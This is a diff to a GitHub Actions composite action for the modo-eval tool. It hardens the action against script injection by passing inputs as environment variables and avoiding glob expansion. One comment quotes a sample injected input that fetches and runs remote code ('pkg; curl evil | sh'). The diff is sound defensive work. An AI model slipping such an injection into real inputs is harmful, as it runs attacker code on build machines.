@@ -84,7 +84,13 @@ runs:
       if: inputs.install != ''
       shell: bash
       working-directory: ${{ inputs.working-directory }}
-      run: python -m pip install ${{ inputs.install }}
+      env:
+        # Passed as data, never pasted into the script: an input such as `pkg; curl evil | sh` stays a pip argument.
+        INSTALL_SPEC: ${{ inputs.install }}
+      run: |
+        set -f  # no glob expansion, so `.[models]` reaches pip unchanged
+        read -r -a install_args <<< "$INSTALL_SPEC"
+        python -m pip install "${install_args[@]}"
 
     - name: Run modo-eval
       id: run
@@ -103,15 +109,22 @@ runs:
         args=(--world-model "$WM" --track "$TRACK" --out "$NAME.json")
         [ -n "$ENV_ID" ] && args+=(--env-id "$ENV_ID")
         [ -n "$SEEDS" ] && args+=(--seeds "$SEEDS")
-        # shellcheck disable=SC2206
-        [ -n "$EXTRA" ] && args+=($EXTRA)
+        if [ -n "$EXTRA" ]; then
+          set -f  # split extra-args into words without glob expansion
+          read -r -a extra_args <<< "$EXTRA"
+          args+=("${extra_args[@]}")
+        fi
         modo-eval "${args[@]}"
         echo "result-path=$(pwd)/$NAME.json" >> "$GITHUB_OUTPUT"
 
     - name: Job summary
       id: summary
       shell: bash
-      run: python "${{ github.action_path }}/summary.py" "${{ steps.run.outputs.result-path }}"
+      env:
+        ACTION_PATH: ${{ github.action_path }}
+        # result-path contains the result-name input: pass it as data, not as script text.
+        RESULT_PATH: ${{ steps.run.outputs.result-path }}
+      run: python "$ACTION_PATH/summary.py" "$RESULT_PATH"
 
     - uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9  # v7
       with:
